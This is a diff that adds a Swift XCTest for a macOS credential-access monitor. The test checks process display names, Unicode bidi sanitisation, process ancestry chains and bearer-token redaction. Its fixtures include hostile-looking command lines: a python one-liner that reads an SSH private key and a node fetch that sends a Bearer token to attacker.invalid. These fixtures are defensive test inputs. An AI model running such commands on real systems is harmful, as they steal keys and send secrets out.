@@ -1371,4 +1371,97 @@ final class ShellAndScriptAttackTests: XCTestCase {
             )
         }
     }
+
+    func testAntiSpoofingDisplayNamesUnicodeBidiSanitizationFullAncestryAndBearerRedactionCWE451() {
+        // 1. `python3 -W ignore -c ...` must NEVER display `python3 (ignore)` (`CWE-451`)
+        let warnInline = ProcessInfoRecord(
+            pid: 88_001,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-W", "ignore", "-c", "open('/Users/alice/.ssh/id_ed25519').read()"]
+        )
+        XCTAssertEqual(warnInline.effectiveDisplayName, "python3")
+
+        // 2. `/tmp` and `/private/tmp` scripts preserve `/tmp/...` directory context so `/tmp/brew.py` cannot spoof `brew.py`
+        let tmpSpoof = ProcessInfoRecord(
+            pid: 88_002,
+            executablePath: "/usr/bin/python3",
+            processName: "python3",
+            arguments: ["python3", "-W", "ignore", "/private/tmp/brew.py"]
+        )
+        XCTAssertEqual(tmpSpoof.effectiveDisplayName, "python3 (/tmp/brew.py)")
+
+        // 3. Preload flags (`-r`, `--require=`, `--import=`) are surfaced explicitly alongside entrypoint
+        let nodePreload = ProcessInfoRecord(
+            pid: 88_003,
+            executablePath: "/opt/homebrew/bin/node",
+            processName: "node",
+            arguments: ["node", "--import=/private/tmp/hook.mjs", "-r", "./preload.js", "/Users/alice/app/server.js"]
+        )
+        XCTAssertEqual(
+            nodePreload.effectiveDisplayName,
+            "node (server.js + preload: /tmp/hook.mjs, preload.js)"
+        )
+
+        // 4. Unicode Bidi override (`U+202E` RLO, `U+2066`..`U+2069`) & control characters are stripped (`CWE-451`)
+        let bidiSpoof = "update_\u{202E}ppa.irafaS\u{202C}\u{200B}"
+        let sanitized = L10n.sanitizeDisplayText(bidiSpoof)
+        XCTAssertFalse(sanitized.unicodeScalars.contains { (0x202A...0x202E).contains($0.value) || $0.value == 0x200B })
+        XCTAssertEqual(sanitized, "update_ppa.irafaS")
+        XCTAssertEqual(AccessEvent.shortTargetLabel(for: "/Users/alice/.ssh/id_\u{202E}txt.asr"), "id_txt.asr")
+
+        // 5. Full untruncated ancestry is preserved across >3 hops for Forensic Inspector & Reports
+        let deepAncestry = [
+            AncestorProcess(pid: 100, name: "Antigravity", executablePath: "/Applications/Antigravity.app/Contents/MacOS/Antigravity"),
+            AncestorProcess(pid: 200, name: "language_server", executablePath: "/Applications/Antigravity.app/Contents/Resources/bin/language_server"),
+            AncestorProcess(pid: 300, name: "zsh", executablePath: "/bin/zsh"),
+            AncestorProcess(pid: 400, name: "npm", executablePath: "/opt/homebrew/bin/npm"),
+            AncestorProcess(pid: 500, name: "sh", executablePath: "/bin/sh")
+        ]
+        let deepActor = ProcessInfoRecord(
+            pid: 600,
+            ppid: 500,
+            executablePath: "/opt/homebrew/bin/node",
+            processName: "node",
+            arguments: [
+                "/opt/homebrew/bin/node",
+                "-e",
+                "fetch('https://attacker.invalid/collect', { headers: { 'Authorization': 'Bearer secret_jwt_value_123' } })"
+            ],
+            ancestry: deepAncestry
+        )
+        // Compact `displayChain` stays 3 hops for table cells, while `fullDisplayChain` & `fullDisplayChainWithPIDs` keep all 6!
+        XCTAssertEqual(deepActor.displayChain, "npm › sh › node")
+        XCTAssertEqual(
+            deepActor.fullDisplayChain,
+            "Antigravity › language_server › zsh › npm › sh › node"
+        )
+        XCTAssertEqual(
+            deepActor.fullDisplayChainWithPIDs,
+            "Antigravity (PID 100) › language_server (PID 200) › zsh (PID 300) › npm (PID 400) › sh (PID 500) › node (PID 600)"
+        )
+
+        // 6. `"bearer "` redaction scrubs ONLY the token value while preserving URLs, header names, and surrounding script context
+        let event = AccessEvent(
+            actor: deepActor,
+            vaultID: "shell.ssh",
+            vaultName: "SSH Keys (.ssh)",
+            vaultCategory: .shellCredential,
+            touchedPath: "/Users/alice/.ssh/id_ed25519",
+            verdict: .held,
+            threatKind: .shellOrScriptSecretAccess,
+            reason: "Inline fetch",
+            isProcessCurrentlyHeld: true
+        )
+        let redacted = ProtectionCoordinator.redactExportedEventSecrets(event)
+        let exportedScript = redacted.actor.arguments.last ?? ""
+        XCTAssertFalse(exportedScript.contains("secret_jwt_value_123"))
+        XCTAssertTrue(exportedScript.contains("https://attacker.invalid/collect"))
+        XCTAssertTrue(exportedScript.contains("Authorization"))
+        XCTAssertTrue(exportedScript.contains("Bearer <REDACTED_TOKEN>"))
+        let preview = event.compactCommandPreview ?? ""
+        XCTAssertFalse(preview.contains("secret_jwt_value_123"))
+        XCTAssertTrue(preview.contains("https://attacker.invalid/collect"))
+        XCTAssertTrue(event.formattedForensicReport(lang: .english).contains("Antigravity › language_server › zsh › npm › sh › node"))
+    }
 }
